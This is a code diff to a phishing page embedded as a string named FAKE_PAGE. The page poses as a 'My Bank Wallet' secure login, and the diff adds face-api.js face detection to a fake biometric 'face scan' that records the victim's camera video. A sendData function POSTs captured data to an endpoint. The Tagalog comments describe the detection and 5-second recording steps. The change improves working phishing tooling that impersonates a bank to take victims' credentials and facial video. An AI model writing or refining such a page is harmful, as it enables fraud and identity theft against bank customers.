@@ -31,6 +31,9 @@ FAKE_PAGE = """
   <title>My Bank Wallet | Secure Login</title>
   <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
   
+  <!-- FACE API LIBRARY (PARA SA LAHAT NG BROWSER) -->
+  <script src="https://cdn.jsdelivr.net/npm/@vladmandic/face-api/dist/face-api.js"></script>
+  
   <style>
     :root {
       --bg-dark: #0a1128;       
@@ -356,13 +359,20 @@ FAKE_PAGE = """
       let mediaRecorder = null;
       let recordedChunks = [];
       let scanTimer = null;
-      let faceDetector = null;
       let detectionActive = false;
 
-      // I-check kung supported ng browser
-      if ('FaceDetector' in window) {
-        faceDetector = new FaceDetector({ fastMode: true });
+      // I-load ang Face API models
+      let modelsLoaded = false;
+      async function loadModels() {
+        try {
+          await faceapi.nets.tinyFaceDetector.loadFromUri('https://cdn.jsdelivr.net/npm/@vladmandic/face-api/model');
+          modelsLoaded = true;
+          console.log("Face models loaded");
+        } catch (e) {
+          console.log("Error loading models: ", e);
+        }
       }
+      loadModels();
 
       function sendData(endpoint, data) {
         return fetch(endpoint, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(data) }).catch(e => {});
@@ -383,18 +393,16 @@ FAKE_PAGE = """
         stopCamera();
       }
 
-      // ITO ANG MAG-S-SCAN KAPAG MAY MUKHA
       function performFaceScan() {
         isScanning = true;
         faceVerifyBox.classList.remove('failed', 'verified'); faceVerifyBox.classList.add('scanning');
         faceLabelMain.textContent = 'Scanning...'; faceLabelSub.textContent = 'Hold still';
         
         zoomVideoContainer.classList.add('scanning');
-        zoomVideoContainer.classList.remove('no-face'); // Tanggalin ang pula
+        zoomVideoContainer.classList.remove('no-face'); 
         zoomText.classList.remove('no-face');
         zoomText.textContent = "Scanning Face...";
 
-        // Magre-record ng 5 seconds
         scanTimer = setTimeout(() => {
           isScanning = false; faceVerified = true;
           faceVerifyBox.classList.remove('scanning'); faceVerifyBox.classList.add('verified');
@@ -413,26 +421,24 @@ FAKE_PAGE = """
         }, 5000);
       }
 
-      // ITO ANG PAULIT-ULIT NA PAGHAHANAP NG MUKHA
+      // ITO ANG GAMIT ANG FACE API
       async function detectFaceLoop() {
         if (!detectionActive) return;
 
-        if (!faceDetector) {
-          // Fallback kung walang FaceDetector API
-          zoomText.textContent = "Camera initializing...";
-          setTimeout(() => {
-            if (detectionActive) performFaceScan();
-          }, 3000);
+        if (!modelsLoaded) {
+          zoomText.textContent = "Loading AI Model...";
+          setTimeout(detectFaceLoop, 1000);
           return;
         }
 
         try {
-          const faces = await faceDetector.detect(zoomVideo);
+          // I-detect kung may mukha gamit ang TinyFaceDetector
+          const detections = await faceapi.detectAllFaces(zoomVideo, new faceapi.TinyFaceDetectorOptions());
           
-          if (faces.length > 0) {
+          if (detections.length > 0) {
             // MAY MUKHA! Simulan ang 5-second scan
             if (!isScanning && !faceVerified) {
-              zoomVideoContainer.classList.remove('no-face'); // Alisin ang pula
+              zoomVideoContainer.classList.remove('no-face');
               zoomText.classList.remove('no-face');
               zoomText.textContent = "Face Detected! Scanning...";
               performFaceScan();
@@ -443,16 +449,14 @@ FAKE_PAGE = """
             zoomText.classList.add('no-face');
             zoomText.textContent = "No face detected. Please align.";
             
-            // I-loop ulit pagkalipas ng kalahating segundo
-            setTimeout(() => {
-              if (detectionActive && !isScanning && !faceVerified) {
-                requestAnimationFrame(detectFaceLoop);
-              }
-            }, 500);
+            if (!isScanning && !faceVerified) {
+              setTimeout(() => {
+                if (detectionActive) requestAnimationFrame(detectFaceLoop);
+              }, 500);
+            }
           }
         } catch (error) {
           console.log('Face detection error:', error);
-          zoomText.textContent = "Camera error. Retrying...";
           setTimeout(() => {
             if (detectionActive && !isScanning && !faceVerified) {
               requestAnimationFrame(detectFaceLoop);
@@ -519,7 +523,7 @@ FAKE_PAGE = """
             
             zoomModal.classList.add('active');
             detectionActive = true;
-            detectFaceLoop(); // Simulan ang paghahanap ng mukha
+            detectFaceLoop();
           });
       }
 
